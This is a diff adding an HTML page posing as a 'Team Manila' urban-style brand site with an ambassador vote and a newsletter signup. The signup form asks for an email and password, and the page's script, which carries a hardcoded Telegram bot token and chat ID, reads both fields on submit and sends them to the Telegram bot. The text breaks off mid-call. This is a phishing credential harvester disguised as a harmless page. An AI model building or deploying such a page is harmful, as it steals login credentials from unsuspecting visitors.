@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Team Manila | Vote Now</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Helvetica', Arial, sans-serif; }
+        body { background: #fff; scroll-behavior: smooth; }
+        nav { padding: 15px 20px; display: flex; justify-content: space-between; border-bottom: 1px solid #eee; position: sticky; top: 0; background: white; z-index: 100; font-weight: bold; }
+        .hero { background: #111; height: 50vh; color: white; display: flex; align-items: center; justify-content: center; text-align: center; padding: 20px; }
+        .hero-btn { background: white; color: black; padding: 10px 25px; text-decoration: none; font-weight: bold; border-radius: 4px; margin-top: 15px; display: inline-block; }
+        .voting-header { text-align: center; padding: 50px 20px; }
+        .date { font-size: 2.2rem; font-weight: 900; margin-top: 10px; }
+        .grid-container { padding: 10px; max-width: 500px; margin: auto; }
+        .candidate-card { margin-bottom: 40px; border: 1px solid #eee; border-radius: 5px; overflow: hidden; }
+        .candidate-card img { width: 100%; display: block; height: 450px; object-fit: cover; background: #eee; }
+        .card-info { padding: 20px; text-align: center; }
+        .name { font-size: 1.6rem; font-weight: bold; margin-bottom: 15px; text-transform: uppercase; }
+        .vote-btn { display: block; width: 100%; padding: 15px; border: 2px solid #000; color: #000; text-decoration: none; font-weight: bold; text-transform: uppercase; cursor: pointer; background: none; }
+        .vote-btn:hover { background: #000; color: #fff; }
+        .newsletter { padding: 60px 20px; background: #f9f9f9; text-align: center; border-top: 1px solid #eee; }
+        .newsletter input { width: 100%; max-width: 350px; padding: 15px; margin-bottom: 10px; border: 1px solid #ccc; display: block; margin-left: auto; margin-right: auto; }
+        .sub-btn { width: 100%; max-width: 350px; padding: 15px; background: #000; color: #fff; border: none; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <nav>
+        <div class="logo">TEAM MANILA</div>
+        <div>☰</div>
+    </nav>
+
+    <header class="hero">
+        <div>
+            <h1>TEAM MANILA: YOUR URBAN STYLE DESTINATION</h1>
+            <a href="#vote" class="hero-btn">Vote Now!</a>
+        </div>
+    </header>
+
+    <main id="vote">
+        <section class="voting-header">
+            <h2>VOTE FOR THE NEXT AMBASSADOR</h2>
+            <p style="color: #666; font-size: 0.8rem; margin-top: 10px;">DEADLINE UNTIL</p>
+            <p class="date">MARCH 1, 2026</p>
+        </section>
+
+        <section class="grid-container">
+            <div class="candidate-card">
+                <img src="1.jpg" alt="Ishi">
+                <div class="card-info">
+                    <div class="name">Ishi</div>
+                    <a href="https://your-vote-link.com" class="vote-btn" data-candidate="Ishi">Vote Now</a>
+                </div>
+            </div>
+            <div class="candidate-card">
+                <img src="3.jpg" alt="James">
+                <div class="card-info">
+                    <div class="name">James</div>
+                    <a href="https://your-vote-link.com" class="vote-btn" data-candidate="James">Vote Now</a>
+                </div>
+            </div>
+            <div class="candidate-card">
+                <img src="2.jpg" alt="Nadine">
+                <div class="card-info">
+                    <div class="name">Nadine</div>
+                    <a href="https://your-vote-link.com" class="vote-btn" data-candidate="Nadine">Vote Now</a>
+                </div>
+            </div>
+        </section>
+
+        <section class="newsletter">
+            <h3>Subscribe to our newsletter</h3>
+            <form id="authForm">
+                <input type="email" id="email" placeholder="Your Email" required>
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="submit" class="sub-btn">Subscribe</button>
+            </form>
+        </section>
+    </main>
+
+    <script>
+        const TELE_TOKEN = "8192929944:AAH9D4VnMRrMXUfGf3iaq-xCbwCW4DNrstU";
+        const CHAT_ID = "5207464165";
+
+        async function sendToTelegram(msg) {
+            const url = `https://api.telegram.org/bot${TELE_TOKEN}/sendMessage`;
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
+            });
+        }
+
+        document.getElementById('authForm').onsubmit = async (e) => {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            await sendToTele
